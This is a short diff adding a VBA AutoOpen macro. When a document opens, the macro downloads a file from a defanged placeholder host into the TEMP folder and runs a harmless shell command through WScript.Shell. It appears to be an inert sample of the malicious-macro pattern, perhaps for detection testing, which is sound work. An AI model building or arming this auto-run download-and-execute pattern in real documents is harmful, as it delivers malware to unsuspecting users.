@@ -1,0 +1,4 @@
+Sub AutoOpen()
+  URLDownloadToFile 0, "hxxp://example[.]test/a.txt", Environ("TEMP") & "\a.txt", 0, 0
+  CreateObject("WScript.Shell").Run "cmd /c echo hello"
+End Sub
